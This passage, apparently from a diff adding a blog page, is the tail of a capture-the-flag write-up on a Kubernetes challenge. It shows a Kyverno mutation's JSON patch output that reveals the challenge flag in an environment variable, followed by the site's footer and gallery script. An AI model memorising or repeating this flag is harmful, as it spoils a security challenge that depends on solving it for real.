+</span></span><span class="line hl"><span class="cl">      <span class="o">{</span>
+</span></span><span class="line hl"><span class="cl">        <span class="s2">&#34;name&#34;</span>: <span class="s2">&#34;FLAG&#34;</span>,
+</span></span><span class="line hl"><span class="cl">        <span class="s2">&#34;value&#34;</span>: <span class="s2">&#34;wiz_k8s_lan_party{you-are-k8s-net-master-with-great-power-to-mutate-your-way-to-victory}&#34;</span>
+</span></span><span class="line hl"><span class="cl">      <span class="o">}</span>
+</span></span><span class="line hl"><span class="cl">    <span class="o">]</span>
+</span></span><span class="line hl"><span class="cl">  <span class="o">}</span>,
+</span></span><span class="line"><span class="cl">  <span class="o">{</span>
+</span></span><span class="line"><span class="cl">    <span class="s2">&#34;path&#34;</span>: <span class="s2">&#34;/metadata/annotations&#34;</span>,
+</span></span><span class="line"><span class="cl">    <span class="s2">&#34;op&#34;</span>: <span class="s2">&#34;add&#34;</span>,
+</span></span><span class="line"><span class="cl">    <span class="s2">&#34;value&#34;</span>: <span class="o">{</span>
+</span></span><span class="line"><span class="cl">      <span class="s2">&#34;policies.kyverno.io/last-applied-patches&#34;</span>: <span class="s2">&#34;inject-env-vars.apply-flag-to-env.kyverno.io: added /spec/containers/0/env\n&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="o">}</span>
+</span></span><span class="line"><span class="cl">  <span class="o">}</span>
+</span></span><span class="line"><span class="cl"><span class="o">]</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div>
+</section>
+
+
+    <footer class="article-meta article-footer">
+    
+    <section class="article-tags">
+        
+            <a href="/tags/ctf/">Ctf</a>
+        
+            <a href="/tags/kubernetes/">Kubernetes</a>
+        
+            <a href="/tags/wiz/">Wiz</a>
+        
+    </section>
+
+
+    </footer>
+
+
+    
+</article>
+
+    
+
+    
+
+     
+    
+        
+
+
+    
+
+    <footer class="site-footer">
+    <section class="copyright">
+        &copy; 
+        
+        2026 Milad&#39;s blog
+    </section>
+    
+    <section class="powerby">
+        Built with <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> <br />
+        Theme <b><a href="https://github.com/CaiJimmy/hugo-theme-stack" target="_blank" rel="noopener" data-version="4.0.3">Stack</a></b> designed by <a href="https://jimmycai.com" target="_blank" rel="noopener">Jimmy</a>
+    </section>
+</footer>
+
+
+    
+
+
+
+<script type="module">
+    import gallery from '\/ts\/gallery.js';
+
+    const articleContent = document.querySelector('.article-content');
+    const shouldLoad = articleContent && (articleContent.querySelectorAll('figure').length > 0 || articleContent.querySelectorAll('img.gallery-image').length > 0);
+    
+    if (shouldLoad) {
+        gallery(articleContent);
+
+        const PhotoSwipeLightbox = (await import("https:\/\/cdn.jsdelivr.net\/npm\/photoswipe@5.4.4\/dist\/photoswipe-lightbox.esm.min.js")).default;
+        const styleHref = "https:\/\/cdn.jsdelivr.net\/npm\/photoswipe@5.4.4\/dist\/photoswipe.css";
+
+        const styleTag = document.createElement('link');
+        styleTag.rel = 'stylesheet';
+        styleTag.href = styleHref;
+        document.head.appendChild(styleTag);
+
+        const lightbox = new PhotoSwipeLightbox({
+            gallerySelector: '.article-content',
+            childSelector: 'figure a.image-link',
+            pswpModule: () => import("https:\/\/cdn.jsdelivr.net\/npm\/photoswipe@5.4.4\/dist\/photoswipe.esm.min.js")
+        });
+        lightbox.init();
+    }
+</script>
+
+    
+
+            </main>
+        </div>
+        
+<script type="text/javascript" src="/ts/main.ab01c214af774e02e9ce5e388c6cf10410c4e08a93d363d9f5ec23d7810a2524.js" defer></script>
+
+
+    </body>
+</html>
